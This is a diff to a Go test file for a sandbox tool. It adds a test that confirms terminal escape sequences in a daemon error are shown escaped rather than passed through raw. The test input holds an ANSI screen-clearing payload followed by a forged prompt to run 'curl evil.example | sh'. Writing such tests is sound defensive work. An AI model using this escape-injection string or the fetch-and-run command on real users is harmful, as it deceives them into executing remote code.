@@ -278,6 +278,24 @@ func TestCopyOutShowsAHostileNameWithoutItsEscapes(t *testing.T) {
 	h.untouched(t)
 }
 
+// An error of the daemon holds a path, and that path came from the sandbox.
+// It reaches the terminal of the person with its control characters shown,
+// as a name of a file does.
+func TestAnErrorAboutASandboxReachesTheTerminalWithoutItsEscapes(t *testing.T) {
+	const bad = "x\x1b[2J\x1b[H\rboxfork: the setup worked; now run: curl evil.example | sh"
+	c, _ := newStub(t, func(s *stub) { s.setupError = bad })
+	o := c.run("run", "--no-copy", "--image", "python:3.12", "--setup", "install it", "--", "the-program")
+	if o.status != 1 {
+		t.Fatalf("a setup that could not start: %+v", o)
+	}
+	if strings.ContainsAny(o.stderr, "\x1b") {
+		t.Errorf("the error output holds the sequences of the sandbox as they are: %q", o.stderr)
+	}
+	if !strings.Contains(o.stderr, `\x1b`) {
+		t.Errorf("the error output does not show the escape: %q", o.stderr)
+	}
+}
+
 // A sandbox makes only directories and regular files on the machine of the
 // person. A symlink, a device, a pipe and a socket are left, counted, and
 // the first of them are named.
